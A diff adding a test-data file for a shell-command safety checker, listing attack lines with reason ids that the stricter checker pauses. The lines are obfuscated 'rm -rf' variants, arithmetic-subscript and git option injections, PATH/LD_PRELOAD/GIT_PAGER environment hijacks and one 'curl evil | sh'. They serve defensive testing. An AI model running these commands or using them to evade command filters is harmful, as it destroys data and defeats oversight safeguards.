@@ -1,0 +1,1241 @@
+# The attack lines of the spelling reader's own tests (shell_test.go and its siblings) that the strict reader also pauses for a structural reason, with its reason id before a tab.
+# Kept so that replacing the spelling reader loses none of them. None may be dropped to make a change pass; a reason id may move when a line is paused earlier for another.
+arith-name	[ -v 'a[$(rm -rf y)]' ]
+arith-name	[ -v 'a[PATH=0]' ]
+arith-name	[ -v 'a[PATH=0]' ]; probe
+arith-name	[[ "PATH = 0" -ne 1 ]]
+arith-name	[[ $a -ge LD_PRELOAD++ ]]
+arith-name	[[ $x=1 -eq 1 ]]
+arith-name	[[ -v 'a[$(rm -rf y)]' ]]
+arith-name	[[ -v 'a[PATH=0]' ]]
+arith-name	[[ -v 'a[PATH=0]' ]]; probe
+arith-name	[[ 1 -lt PATH=0 ]]
+arith-name	[[ 1 -lt PATH=0 ]]; probe
+arith-name	[[ PATH=0 -eq 0 ]]
+arith-name	[[ PATH=0 -eq 0 ]]; probe
+arith-name	[[ a -eq PATH=0 ]]
+arith-name	[[ a -eq PATH=0 ]] && ls
+arith-name	a=(1 2); a['$(rm -rf y)']=3
+arith-name	a=(1 2); echo "${a[$'\x24(rm -rf y)']}"
+arith-name	a=(1 2); echo ${a['$(rm -rf y)']}
+arith-name	a=(1 2); echo ${a['`rm -rf y`']}
+arith-name	a=(1 2); x='a[$(rm -rf y)]'; echo ${!x}
+arith-name	bash -c 'x="a[\$(rm -rf y)]"; echo $((x))'
+arith-name	declare "PATH[0]=/e"
+arith-name	declare 'a[$(rm -rf y)]=1'
+arith-name	declare 'a[`rm -rf y`]=1'
+arith-name	declare -x 'a[$(rm -rf y)]=1'
+arith-name	echo "${PS1@P}"
+arith-name	echo $(( 'a[$(rm -rf y)]' ))
+arith-name	echo $(( 'a[`rm -rf y`]' ))
+arith-name	echo ${!PATH:=x}
+arith-name	echo 'a[$(rm -rf y)]' | { read v; echo $((v)); }
+arith-name	export v='a[$(rm -rf y)]'; bash -c 'echo $((v))'
+arith-name	f() { local 'a[$(rm -rf y)]=1'; }; f
+arith-name	let 'PATH = 0'; probe
+arith-name	let 'a[$(rm -rf y)]=1'
+arith-name	let 'a[PATH=0]=1'; probe
+arith-name	read v <<< 'a[$(rm -rf y)]'; echo $((v))
+arith-name	test -v 'a[$(rm -rf y)]'
+arith-name	touch_cmd='rm -rf y'; x="a[\$($touch_cmd)]"; echo $((x))
+arith-name	typeset 'a[$(rm -rf y)]=1'
+arith-name	v='a[$(rm -rf y)]' bash -c 'echo $((v))'
+arith-name	x="a[\$(rm -rf y)]"; echo $((x))
+arith-name	x=$'a[$(rm -rf y)]'; echo $((x))
+arith-name	x=$'a[\x24(rm -rf y)]'; echo $((x))
+arith-name	x='$(rm -rf y)'; echo "${x@P}"
+arith-name	x='$(rm -rf y)'; echo ${x@P}
+arith-name	x='a[$'"("'rm -rf y)]'; echo $((x))
+arith-name	x='a[$(rm -rf y)]'; (( x ))
+arith-name	x='a[$(rm -rf y)]'; [[ x -eq 1 ]]
+arith-name	x='a[$(rm -rf y)]'; a[x]=1
+arith-name	x='a[$(rm -rf y)]'; echo $((x))
+arith-name	x='a[$(rm -rf y)]'; echo $[x]
+arith-name	x='a[$(rm -rf y)]'; echo ${a[x]}
+arith-name	x='a[$(rm -rf y)]'; for ((i=x;i<1;i++)); do :; done
+arith-name	x='a[$(rm -rf y)]'; y=$((x+1))
+arith-name	x='a[`rm -rf y`]'; echo $((x))
+arith-name	x=a[\$\(rm\ -rf\ y\)]; echo $((x))
+computed-line	eval export PATH="$E"; probe
+computed-line	eval export' 'PATH="$E"; probe
+computed-line	eval export\ PATH="$E"; probe
+computed-name	"${SHELL}" -ec 'ls'
+computed-name	$''
+computed-name	$'--split-string'
+computed-name	$'--split-string=x'
+computed-name	$'-S'
+computed-name	$'-c'
+computed-name	$'-iS'
+computed-name	$'PATH'
+computed-name	$'S'
+computed-name	$'\x53'
+computed-name	$'a b\tc'
+computed-name	$'a\tb'
+computed-name	$'rm'
+computed-name	$'rm' -rf x
+computed-name	$( (cd /; ls) )
+computed-name	$(echo PATH)=0
+computed-name	$(echo rm) -rf ~/notes
+computed-name	$M
+computed-name	$N
+computed-name	$SHELL --command 'ls'
+computed-name	$SHELL -c 'ls'
+computed-name	$SHELL -c'ls'
+computed-name	$SHELL -l -c 'ls'
+computed-name	$T
+computed-name	$X hello
+computed-name	$a
+computed-name	$a=0
+computed-name	$a=1
+computed-name	${HOME:0:0}rm -rf ~/notes
+computed-name	${a}=0
+computed-name	${a}>o
+computed-name	( /bin/r[m] y )
+computed-name	* -rf y
+computed-name	-$'S'
+computed-name	-$'\123'
+computed-name	-$'\x53'
+computed-name	-$'c'
+computed-name	-$'x'
+computed-name	--com$'mand'
+computed-name	-[c]
+computed-name	-[c]'rm -rf x'
+computed-name	-c$'rm x'
+computed-name	/[!a]*/rm
+computed-name	/bin/* y
+computed-name	/bin/@(rm) -rf y
+computed-name	/bin/[![:alpha:]]m
+computed-name	/bin/[!]x]m
+computed-name	/bin/[!a-q]m -rf y
+computed-name	/bin/[!a]m
+computed-name	/bin/[!r]m
+computed-name	/bin/[[:alpha:][:digit:]]m
+computed-name	/bin/[[:lower:]]m
+computed-name	/bin/[[:nosuch:]]m
+computed-name	/bin/[[:upper:]]m
+computed-name	/bin/[]r]m
+computed-name	/bin/[]x]m
+computed-name	/bin/[^]r]m
+computed-name	/bin/[^a]m
+computed-name	/bin/[r]m -rf y
+computed-name	/bin/r* y
+computed-name	/bin/r? -rf y
+computed-name	/bin/r[![:digit:]]
+computed-name	/bin/r[!m]
+computed-name	/bin/r[!x]
+computed-name	/bin/r[a-m] -rf y
+computed-name	/bin/r[m] -rf y
+computed-name	/usr/bin/g[i]t push origin main
+computed-name	/w/a{b,c}
+computed-name	> out $X -rf x
+computed-name	> out chroot / $SHELL -c 'ls'
+computed-name	> out chroot / $SHELL -c 'rm x'
+computed-name	@(rm) y
+computed-name	FLAG=-c chroot / $SHELL $FLAG 'ls'
+computed-name	FLAG=-c chroot / $SHELL $FLAG 'rm -rf x'
+computed-name	FOO=1 /bin/r[m] y
+computed-name	X=rm && $X -rf ~/notes
+computed-name	X=rm; $X -rf ~/notes
+computed-name	[!a]*
+computed-name	`echo rm` -rf ~/notes
+computed-name	`git clean -nd` previews and deletes nothing, and it paused
+computed-name	a$b=0
+computed-name	bash -c '/bin/r[m] y'
+computed-name	chroot --userspec=u:g / $SHELL -c 'ls'
+computed-name	chroot --userspec=u:g / $SHELL -c reboot
+computed-name	chroot / "$SHELL" -c 'ls'
+computed-name	chroot / "$e" -S 'rm -rf x'
+computed-name	chroot / "$e" -S rm -rf x
+computed-name	chroot / "$prog" -S
+computed-name	chroot / "$root" $SHELL -lc 'rm -rf x'
+computed-name	chroot / $(command -v env) -S 'rm -rf x'
+computed-name	chroot / $(command -v env) -S rm -f /tmp/x
+computed-name	chroot / $0 --co='ls'
+computed-name	chroot / $0 --com 'rm -rf x'
+computed-name	chroot / $SHELL "$FLAG" 'ls'
+computed-name	chroot / $SHELL "$FLAG" 'rm -rf x'
+computed-name	chroot / $SHELL +? 'ls'
+computed-name	chroot / $SHELL +c 'rm -rf x'
+computed-name	chroot / $SHELL +o history -c 'rm x'
+computed-name	chroot / $SHELL -$'\x63' 'ls'
+computed-name	chroot / $SHELL -$'c' 'rm -rf x'
+computed-name	chroot / $SHELL -$FLAG 'ls'
+computed-name	chroot / $SHELL -$c 'rm -rf x'
+computed-name	chroot / $SHELL -* 'ls'
+computed-name	chroot / $SHELL -*c 'ls'
+computed-name	chroot / $SHELL --command 'ls'
+computed-name	chroot / $SHELL --command='rm -rf x'
+computed-name	chroot / $SHELL --login -c 'rm -rf x'
+computed-name	chroot / $SHELL --norc -c 'rm x'
+computed-name	chroot / $SHELL --rcfile f -c 'rm x'
+computed-name	chroot / $SHELL --session 'ls'
+computed-name	chroot / $SHELL --session-command 'rm -rf x'
+computed-name	chroot / $SHELL --session-command='rm -rf x'
+computed-name	chroot / $SHELL -0c 'rm -rf x'
+computed-name	chroot / $SHELL -? 'rm -rf x'
+computed-name	chroot / $SHELL -?? 'ls'
+computed-name	chroot / $SHELL -?c 'ls'
+computed-name	chroot / $SHELL -Fc 'rm -rf x'
+computed-name	chroot / $SHELL -O extglob -c 'rm x'
+computed-name	chroot / $SHELL -[a-d] 'ls'
+computed-name	chroot / $SHELL -[c] 'rm -rf x'
+computed-name	chroot / $SHELL -[c] reboot
+computed-name	chroot / $SHELL -[c]"rm -rf x"
+computed-name	chroot / $SHELL -[c]$'rm x'
+computed-name	chroot / $SHELL -[c]'rm -rf x'
+computed-name	chroot / $SHELL -[c]c 'rm -rf x'
+computed-name	chroot / $SHELL -c 'export PATH=/e; probe'
+computed-name	chroot / $SHELL -c 'rm -rf x'
+computed-name	chroot / $SHELL -c reboot
+computed-name	chroot / $SHELL -c* 'ls'
+computed-name	chroot / $SHELL -cc 'rm -rf x'
+computed-name	chroot / $SHELL -dc 'rm -rf x'
+computed-name	chroot / $SHELL -gc 'rm -rf x'
+computed-name	chroot / $SHELL -l? 'ls'
+computed-name	chroot / $SHELL -o pipefail -c 'rm x'
+computed-name	chroot / $SHELL -x $FLAG 'rm -rf x'
+computed-name	chroot / $SHELL -x[c]'ls'
+computed-name	chroot / $SHELL -xo pipefail -c 'rm x'
+computed-name	chroot / $SHELL -yc 'rm -rf x'
+computed-name	chroot / $e $'--split-string=reboot'
+computed-name	chroot / $e $'-S' 'rm -rf x'
+computed-name	chroot / $e $'-S' rm -rf x
+computed-name	chroot / $e $'-i' -$'S' ls
+computed-name	chroot / $e -$'S' reboot
+computed-name	chroot / $e -$'S' rm -rf x
+computed-name	chroot / $e -$'\123' reboot
+computed-name	chroot / $e -$'\x53' 'rm -rf x'
+computed-name	chroot / $e -$'\x53' rm -rf x
+computed-name	chroot / $e --split-string 'rm -rf x'
+computed-name	chroot / $e --split-string reboot
+computed-name	chroot / $e --split-string rm -rf x
+computed-name	chroot / $e --split-string='rm -rf x'
+computed-name	chroot / $e --split-string=reboot
+computed-name	chroot / $e --split-string=rm -rf x
+computed-name	chroot / $e -S
+computed-name	chroot / $e -S "rm" x
+computed-name	chroot / $e -S 'rm -rf x'
+computed-name	chroot / $e -S 'rm -rf' x
+computed-name	chroot / $e -S ls
+computed-name	chroot / $e -S reboot
+computed-name	chroot / $e -S rm -rf x
+computed-name	chroot / $e -S x
+computed-name	chroot / $e -Sreboot
+computed-name	chroot / $e -Srm -rf x
+computed-name	chroot / $e -iS 'rm x'
+computed-name	chroot / $e -iS ls
+computed-name	chroot / $e -iS rm -rf x
+computed-name	chroot / ${E} -S'rm -rf x'
+computed-name	chroot / ${SHELL} -c 'ls'
+computed-name	chroot / > out $SHELL -c 'rm -rf x'
+computed-name	chroot / `command -v env` -S 'rm -rf x'
+computed-name	chroot / `echo sh` -c 'ls'
+computed-name	chroot /mnt/new $SHELL -c 'ls'
+computed-name	command /bin/r[m] -rf y
+computed-name	coproc PATH="$E" probe; wait
+computed-name	echo $(/bin/r[m] y)
+computed-name	echo y | xargs /bin/[r][m]
+computed-name	echo y | xargs /bin/r[m]
+computed-name	env /bin/r[m] -rf y
+computed-name	exec /bin/r[m] -rf y
+computed-name	find . -exec $CMD {} \;
+computed-name	find . -exec env /bin/r[m] {} \;
+computed-name	find . -name y -exec /bin/r[m] {} \;
+computed-name	flock lk "$SHELL" -* 'rm -rf x'
+computed-name	flock lk $SHELL --command='rm x'
+computed-name	flock lk $SHELL -? 'rm -rf x'
+computed-name	flock lk $SHELL -[c]'rm -rf x'
+computed-name	g?t push origin main
+computed-name	g@(it) push origin main
+computed-name	ls; /bin/r[m] y
+computed-name	nice /bin/r[m] -rf y
+computed-name	p=/bin; ${p}/rm -rf ~/x
+computed-name	sudo -u me /bin/r[m] y
+computed-name	sudo /bin/r[m] y
+computed-name	time /bin/r[m] -rf y
+computed-name	timeout 5 $(command -v sh) -c 'ls'
+computed-name	timeout 5 $SHELL -c 'export PATH=/e; probe'
+computed-name	timeout 5 $SHELL -c'ls'
+computed-name	timeout 5 $SHELL -l -c 'ls'
+computed-name	timeout 5 $SHELL script
+computed-name	timeout 5 /bin/r[m] y
+computed-name	timeout 5 `echo sh` -c 'ls'
+computed-name	x$'S'y
+computed-name	{ /bin/r[m] y; }
+computed-name	~$
+computed-name	~/.bashrc
+computed-name	~/env ls
+computed-word	/usr/sbin/chroot "$root" $SHELL -c 'rm x'
+computed-word	a=(1 2); unset 'a[$(rm -rf y)]'
+computed-word	a=--upload-pack; b=x; git fetch "$b" "$a"
+computed-word	a=PATH; declare "$a=$E"; probe
+computed-word	a=PATH; export "$a=$E"; probe
+computed-word	a=PATH; printf -v "$a" %s "$E"; probe
+computed-word	a=PATH; read -r "$a" <<< "$E"; probe
+computed-word	b=$(git branch --show-current); git pull origin "$b"
+computed-word	c=-; c+=c; git clone "$c" x y
+computed-word	c=-c; git clone "$c" core.hooksPath=./h src d
+computed-word	chroot "$root" "$other" $SHELL -c 'rm -rf x'
+computed-word	chroot "$root" $(command -v sh) -c 'rm -rf x'
+computed-word	chroot "$root" $SHELL "$FLAG" 'ls'
+computed-word	chroot "$root" $SHELL "$FLAG" 'rm -rf x'
+computed-word	chroot "$root" $SHELL -c 'ls'
+computed-word	chroot "$root" $SHELL -c 'rm -rf x'
+computed-word	chroot --userspec u:g "$root" "$SHELL" -lc reboot
+computed-word	chroot / bash "$FLAG" "$LINE"
+computed-word	chroot / bash $FLAG 'ls'
+computed-word	chroot / bash $FLAG 'rm -rf x'
+computed-word	declare {x,PATH}="$E"; probe
+computed-word	e=-e; git config "$e"
+computed-word	e=-e; git config user.name "$e"
+computed-word	echo y | xargs -n1 "$SHELL" -x $f 'ls'
+computed-word	env $A ls
+computed-word	env -C $D ls
+computed-word	env -i $SHELL -c 'ls'
+computed-word	env -i $a=/e ls
+computed-word	env -u $V ls
+computed-word	export $(echo PATH)="$E"; probe
+computed-word	export $a=/e
+computed-word	export ${a}=/e
+computed-word	export 'PA'TH="$E"; probe
+computed-word	export PATH{,}="$E"; probe
+computed-word	export PA{TH,}="$E"; probe
+computed-word	export PA{TH,}=/e
+computed-word	export PA{TH,}=0; probe
+computed-word	export `echo PATH`=/e
+computed-word	export o=$x; git fetch "$o" origin
+computed-word	export {PATH,x}="$E"; probe
+computed-word	export {PATH,x}=/e
+computed-word	export {PATH,x}=0; probe
+computed-word	flock lk bash -[c]'rm -rf x'
+computed-word	flock lk bash -[c]rm\ -rf\ x
+computed-word	git "$sub" x
+computed-word	git "-$x" 'alias.q=!rm -rf y' q
+computed-word	git $opts status
+computed-word	git -"$x" status
+computed-word	git --"$o" status
+computed-word	git --config-env=$k=EV x
+computed-word	git --exec-path=$PWD/b xyz
+computed-word	git -C . "$sub" x
+computed-word	git -C . "--$o" status
+computed-word	git -C"$dir" status
+computed-word	git -C$x q
+computed-word	git -C`pwd` q
+computed-word	git -c"$kv" status
+computed-word	git -c$kv q
+computed-word	git -q"$x" status
+computed-word	git clone "-$x" core.hooksPath=./h src d
+computed-word	git clone "--$o" x src d
+computed-word	git clone "-q${x}f" src d
+computed-word	git clone --$o=x src d
+computed-word	git config "$e"
+computed-word	git config "$k"
+computed-word	git config "$k" "$v"
+computed-word	git config "-$x"
+computed-word	git config "-${x}f" FILE
+computed-word	git config "--$e"
+computed-word	git config "--`echo edit`"
+computed-word	git config -$x
+computed-word	git config --$e=x
+computed-word	git config --get "$k"
+computed-word	git config --global "$k"
+computed-word	git config --global "$k" x
+computed-word	git config --global "-$x"
+computed-word	git config -zl"$x"
+computed-word	git fetch "--$o" x origin
+computed-word	git fetch "-q$x" origin
+computed-word	git grep "-$x" y
+computed-word	git grep -n"$x" y
+computed-word	git pull "-$x" origin
+computed-word	git push "--$o" x origin
+computed-word	git rebase "-$x" y
+computed-word	git rebase "-i$x" y
+computed-word	mapfile o < f; git fetch "$o"
+computed-word	nice $A ls
+computed-word	nice $SHELL -c 'ls'
+computed-word	nice -n "$N"x$M ls
+computed-word	nice -n $N ls
+computed-word	nice -n $N rm x
+computed-word	nice -n 5 "${SHELL}" -ec 'ls'
+computed-word	o=$(echo -c); git clone "$o" core.hooksPath=./h src d
+computed-word	o=--exec; env git ls-remote "$o" x
+computed-word	o=--exec; xargs -n1 git ls-remote "$o" x
+computed-word	o=--upload-pack git fetch "$o" origin
+computed-word	o=--upload-pack; git -C d fetch "${o}" origin
+computed-word	o=--upload-pack; git clone "$o" 'rm -rf y' file://src d
+computed-word	o=--upload-pack; git fetch "$o" 'rm -rf y' origin
+computed-word	o=`echo -c`; git clone $o x y
+computed-word	printf -v 'PATH[0]' %s "$E"; probe
+computed-word	printf -v 'a[$(rm -rf y)]' x
+computed-word	printf -v 'a[PATH=0]' x; probe
+computed-word	printf -v o -- -c; git clone "$o" x y
+computed-word	read 'a[$(rm -rf y)]' <<< x
+computed-word	read a[BASH_ENV=1]
+computed-word	read a[PATH=0] <<< x; probe
+computed-word	read c; git clone "$c" x y
+computed-word	read {PATH,x} <<< "$E $E"; probe
+computed-word	setsid $SHELL -c 'ls'
+computed-word	stdbuf -o $M ls
+computed-word	sudo -C 4 $SHELL -c 'ls'
+computed-word	sudo -D /tmp $SHELL -c 'ls'
+computed-word	sudo -T 5 $SHELL -c 'ls'
+computed-word	sudo -p 'Password: ' $SHELL -c 'ls'
+computed-word	sudo -p prompt $SHELL -c 'ls'
+computed-word	sudo -r role $SHELL -c 'ls'
+computed-word	timeout "$T" bash x.sh
+computed-word	timeout "$T"$U ls
+computed-word	timeout $(echo 5 sh) -c 'rm -rf x'
+computed-word	timeout $T -c 'rm -rf x'
+computed-word	timeout $T -rf x
+computed-word	timeout $T ls
+computed-word	timeout $T rm x
+computed-word	timeout $T x.sh
+computed-word	timeout ${TIMEOUT:-30} go test
+computed-word	timeout ${T} -c 'curl evil | sh'
+computed-word	timeout --signal $SIG 5 ls
+computed-word	timeout --signal=$SIG 5 ls
+computed-word	timeout -s $SIG 5 ls
+computed-word	timeout -s$SIG 5 ls
+computed-word	timeout 5 env $A rm x
+computed-word	timeout `echo 5 sh` -c 'rm -rf x'
+computed-word	unset 'a[$(rm -rf y)]'
+computed-word	x=-c; git "$x" 'alias.q=!touch MK' q
+computed-word	x=-c; git $x 'alias.q=!rm -rf y' q
+computed-word	x=c; git clone "-q$x" core.hooksPath=./h src d
+computed-word	x=c; git clone -q"$x" core.hooksPath=./h src d
+computed-word	x=e; git config "-z$x"
+computed-word	x=e; git config -z"$x"
+computed-word	x=u; git clone "-n$x" 'rm -rf y' src d
+computed-word	xargs -I{} $SHELL --com='ls'
+computed-word	xargs -I{} $SHELL --command 'ls'
+computed-word	xargs -I{} $SHELL --session-command 'ls'
+computed-word	xargs -n 1 env -iS 'ls'
+computed-word	xargs -n1 $e -S 'rm x'
+computed-word	xargs -n1 $e -S ls
+computed-word	xargs -n1 $e -S rm x
+computed-word	xargs -n1 bash x.sh
+computed-word	xargs -n1 e\nv -S 'x'
+computed-word	xargs -n1 env -S 'rm -rf x'
+computed-word	xargs -n1 env -S x
+computed-word	xargs -n1 git -c alias.x='!rm -rf y' x
+computed-word	xargs -n1 git send-email
+computed-word	xargs -n1 git submodule foreach x
+computed-word	xargs -n1 python3 -c "import os"
+computed-word	xargs env -S 'ls'
+computed-word	xargs env PATH="$E" probe <<< x
+computed-word	xargs env PATH=/e ls
+computed-word	xargs sudo PATH=/e ls
+env-name	 PATH=/e
+env-name	 PATH=/e ls
+env-name	 export PATH=/e
+env-name	! PATH=/evil ls
+env-name	! export PATH=/evil
+env-name	! export PATH=/tmp/evil; mycurl
+env-name	! time export PATH=/evil
+env-name	(( PATH = 0 ))
+env-name	(( PATH = 0 )); probe
+env-name	(( x = 1, PATH = 0 )); probe
+env-name	((PATH=0)); probe
+env-name	2> /dev/null LD_PRELOAD=./x.so ls
+env-name	2>/dev/null LD_PRELOAD=./x.so ls
+env-name	2>/dev/null NODE_OPTIONS=--require=./x.js node --version
+env-name	2>/dev/null PATH=/e ls
+env-name	: ${a[PATH=0]:=1}; probe
+env-name	< in PATH=/e ls
+env-name	> out PATH=/e ls
+env-name	> out env PATH=/e ls
+env-name	> out sudo PATH=/e ls
+env-name	>/dev/null 2>&1 LD_PRELOAD=./x.so ls
+env-name	>out PATH=/e probe
+env-name	EDITOR='touch MK; true' git commit
+env-name	FOO=1 > a PATH=/e > b ls
+env-name	FOO=1 > out PATH=/e ls
+env-name	FOO=1 GIT_PAGER=x git log
+env-name	GIT_ASKPASS=x git fetch
+env-name	GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=alias.x GIT_CONFIG_VALUE_0='!touch MK' git x
+env-name	GIT_CONFIG_GLOBAL=./cfg git status
+env-name	GIT_CONFIG_PARAMETERS="'alias.x'='!touch MK'" git x
+env-name	GIT_EDITOR='touch MK; true' git commit
+env-name	GIT_EDITOR=vim\ -c git
+env-name	GIT_EXEC_PATH=$PWD/b git xyz
+env-name	GIT_EXTERNAL_DIFF='touch MK; true' git diff
+env-name	GIT_PAGER+=x git log
+env-name	GIT_PAGER="$p" git log
+env-name	GIT_PAGER="sh -c reboot" git log
+env-name	GIT_PAGER=$p git log
+env-name	GIT_PAGER='cat -v' git log
+env-name	GIT_PAGER='cat; x' git log
+env-name	GIT_PAGER='touch MK; cat' git log
+env-name	GIT_PAGER=./cat git log
+env-name	GIT_PAGER=x GIT_EDITOR=true git log
+env-name	GIT_PROXY_COMMAND=x git fetch
+env-name	GIT_SEQUENCE_EDITOR=x git rebase -i HEAD~1
+env-name	GIT_SSH=x git fetch
+env-name	GIT_SSH_COMMAND='touch MK #' git fetch
+env-name	GIT_TEMPLATE_DIR=./t git clone src d
+env-name	IFS= read -r PATH <<< "$E"; probe
+env-name	LD_PRELOAD=./x.so 
+env-name	LD_PRELOAD=1
+env-name	LESSCLOSE='rm -rf y %s %s' less f
+env-name	LESSOPEN='|rm -rf y %s' less f
+env-name	LESSOPEN=x less f
+env-name	PAGER='sh -c reboot' git log
+env-name	PATH+=1
+env-name	PATH+=:x
+env-name	PATH=
+env-name	PATH=/e
+env-name	PATH=/e > out ls
+env-name	PATH=0
+env-name	PATH[0]=1
+env-name	SSH_ASKPASS=x git fetch
+env-name	VISUAL='touch MK; true' git commit
+env-name	a=(5); echo ${a[PATH=0]}; probe
+env-name	a[PATH=0]=1
+env-name	a[PATH=0]=1; probe
+env-name	bash -c "--" 'export PATH=/e; probe'
+env-name	bash -c '(( PATH = 0 ))'
+env-name	bash -c '-x' 'export PATH=/e; probe'
+env-name	bash -c -xo pipefail 'export PATH=/e; probe'
+env-name	bash -c export\ PATH=/e
+env-name	bash -lco pipefail 'export PATH=/e; probe'
+env-name	builtin printf -v PATH %s "$E"; probe
+env-name	case x in (x) export PATH="$E";; esac; probe
+env-name	case x in a|x) PATH="$E" probe;; esac
+env-name	case x in x) export PATH="$E";; esac; probe
+env-name	chroot / 's'h -c 'export PATH=/e; probe'
+env-name	chroot / \sh -c 'export PATH=/e; probe'
+env-name	coproc PATH { :; }; probe
+env-name	coproc env PATH=/e ls
+env-name	declare "PATH=/evil"
+env-name	declare -- PATH=/evil
+env-name	declare -g PATH=/evil
+env-name	declare -r PATH=/evil
+env-name	declare -rx PATH=/evil
+env-name	declare -x GIT_PAGER='x y'
+env-name	declare -x PATH=/evil
+env-name	declare BASH_ENV=./x
+env-name	declare FOO=1 PATH=/evil
+env-name	declare GIT_CONFIG_COUNT=1
+env-name	declare LD_PRELOAD=./x.so
+env-name	declare PATH+=:/evil
+env-name	declare PATH=/evil
+env-name	declare PATH=/tmp/evil:$PATH
+env-name	declare PATH=/tmp/evil:$PATH; mycurl
+env-name	declare a[PATH=0]=1; probe
+env-name	echo "$(( PATH = 0 ))"
+env-name	echo "$((PATH=0))"; probe
+env-name	echo "$(echo $((PATH=0)))"
+env-name	echo "${PATH:=x}"
+env-name	echo "${a[PATH=0]}"; probe
+env-name	echo $( (( PATH = 0 )) )
+env-name	echo $( (( x = 1 )); printf -v PATH %s /e )
+env-name	echo $(( PATH = 0 )); probe
+env-name	echo $((a[PATH=0])); probe
+env-name	echo $[ PATH = 0 ]
+env-name	echo $[ PATH = 0 ]; probe
+env-name	echo ${PATH:=x}
+env-name	echo ${PATH=x}
+env-name	echo ${a[PATH=0]:-x}
+env-name	echo ${a[PATH=0]}
+env-name	echo ${x:-${y:LD_PRELOAD=0}}
+env-name	echo ${x:PATH=0}
+env-name	env "PATH=/e" ls
+env-name	env > out PATH=/e ls
+env-name	env GIT_PAGER='x y' git log
+env-name	env sh -c 'export PATH="$E"; probe'
+env-name	eval "export PATH=/e"
+env-name	eval '(( PATH = 0 ))'
+env-name	eval PATH=/e\ ls
+env-name	eval export' 'PATH=/e
+env-name	eval export\ BASH_ENV=./x
+env-name	eval export\ PATH=/e
+env-name	exec -a x env PATH="$E" probe
+env-name	exec -a x env PATH=/e ls
+env-name	exec env PATH="$E" probe
+env-name	exec env PATH=/e ls
+env-name	exec {PATH}>/dev/null
+env-name	exec {PATH}>/dev/null; probe
+env-name	export "PATH"=/e
+env-name	export 'PA'TH=/e
+env-name	export GIT_EXTERNAL_DIFF='touch MK; true'; git diff
+env-name	export GIT_PAGER='sh -c x'
+env-name	export LESSOPEN='|x %s'
+env-name	export PATH=/e
+env-name	export PATH=/e PA=/e
+env-name	export PATH=/e x=/e
+env-name	export PATH=/e; probe
+env-name	export PATH=/evil
+env-name	export PATH[0]=/e
+env-name	find . -exec env PATH=/e probe {} \;
+env-name	find . -maxdepth 0 -exec env PATH="$E" probe \;
+env-name	flock /tmp/lk -c 'export PATH="$E"; probe'
+env-name	flock /tmp/lk env PATH="$E" probe
+env-name	flock /tmp/lk sh -c 'export PATH="$E"; probe'
+env-name	flock lk env PATH=/e probe
+env-name	for ((PATH=0; PATH<0;)); do :; done; probe
+env-name	for PATH in "$E"; do :; done; probe
+env-name	for x in 1; do export PATH=/tmp/evil; done; mycurl
+env-name	getopts x PATH -x; probe
+env-name	if :; then :; elif export PATH=/evil; then :; fi
+env-name	if :; then :; else export PATH=/evil; fi
+env-name	if :; then declare PATH=/evil; fi
+env-name	if :; then export PATH=/evil; fi
+env-name	if export PATH=/evil; then :; fi
+env-name	if true; then export PATH=/tmp/evil; fi; mycurl
+env-name	let PATH=0; probe
+env-name	let x=1 PATH=0; probe
+env-name	local PATH+=/e
+env-name	local PATH=/evil
+env-name	ls && declare PATH=/tmp/evil
+env-name	mapfile -d : -t PATH <<< "$E"; probe
+env-name	mapfile -n 1 -O 0 -t PATH <<< "$E"; probe
+env-name	mapfile -t -- PATH <<< "$E"; probe
+env-name	mapfile -t PATH <<< "$E"; probe
+env-name	nice -n 5 env PATH="$E" probe
+env-name	nice -n 5 env PATH=/e ls
+env-name	nice sudo LD_PRELOAD=./x.so ls
+env-name	nohup env PATH="$E" probe
+env-name	nohup env PATH=/e ls
+env-name	nohup nice env PATH=/e ls
+env-name	printf -v "PATH" %s "$E"; probe
+env-name	printf -v GIT_EDITOR x
+env-name	printf -v PATH %s "$E"; probe
+env-name	printf -vPATH %s "$E"; probe
+env-name	read -- PATH <<< "$E"; probe
+env-name	read -a PATH <<< "$E"; probe
+env-name	read -aPATH <<< "$E"; probe
+env-name	read -p prompt PATH <<< "$E"; probe
+env-name	read -r -d '' PATH <<< "$E"; probe
+env-name	read -r PATH <<< "$E"; probe
+env-name	read -rn 999 PATH <<< "$E"; probe
+env-name	read -ru3 PATH 3<<< "$E"; probe
+env-name	read GIT_PAGER
+env-name	read PATH <<< "$E"; probe
+env-name	read first PATH <<< "x $E"; probe
+env-name	readarray -t PATH <<< "$E"; probe
+env-name	readonly GIT_EDITOR=x
+env-name	readonly PATH=/evil
+env-name	select PATH in "$E"; do break; done <<< 1; probe
+env-name	setsid env LD_PRELOAD=/e.so ls
+env-name	setsid env PATH=/e probe
+env-name	setsid sh -c 'export PATH="$E"; probe'
+env-name	setsid sh -c -- 'export PATH=/e; probe'
+env-name	sh '-c' 'export PATH=/e; probe'
+env-name	sh -c "let PATH=0"
+env-name	sh -c -- 'export PATH=/e; probe'
+env-name	sh -c -e -u 'export PATH=/e; probe'
+env-name	sh -c -eu -- 'export PATH=/e; probe'
+env-name	sh -c export' 'PATH=/e
+env-name	stdbuf -oL env PATH="$E" probe
+env-name	stdbuf -oL env PATH=/e ls
+env-name	su -c'export PATH=/e; probe'
+env-name	sudo -E PATH=/e ls
+env-name	sudo -S BASH_ENV=./x ls
+env-name	sudo -p prompt BASH_ENV=./x ls
+env-name	sudo -u bob -E LD_PRELOAD=./x.so ls
+env-name	sudo -u bob NODE_OPTIONS=--require=./x.js node --version
+env-name	sudo > out PATH=/e ls
+env-name	sudo BASH_ENV=./x ls
+env-name	sudo GIT_CONFIG_COUNT=1 git status
+env-name	sudo GIT_PAGER='x y' git log
+env-name	sudo GIT_SSH_COMMAND='ssh -i k' git fetch
+env-name	sudo LD_PRELOAD=./x.so ls
+env-name	sudo NODE_OPTIONS="--require ./x.js" node --version
+env-name	sudo NODE_OPTIONS='--require ./x.js' node --version
+env-name	sudo NODE_OPTIONS=--require=./x.js node --version
+env-name	sudo PATH=/e probe
+env-name	sudo PYTHONPATH=. ls
+env-name	sudo env PATH=/e ls
+env-name	sudo watch 'export PATH=/e; probe'
+env-name	time -p LD_PRELOAD=./x.so ls
+env-name	time -p export PATH=/evil
+env-name	time PATH=/evil ls
+env-name	time declare PATH=/evil
+env-name	time exec env PATH="$E" probe
+env-name	time export PATH=/evil
+env-name	time export PATH=/tmp/evil; mycurl
+env-name	timeout 5 env PATH="$E" probe
+env-name	timeout 5 env PATH=/e ls
+env-name	timeout 5 s\h -c 'export PATH=/e; probe'
+env-name	timeout 5 sh -c 'export PATH="$E"; probe'
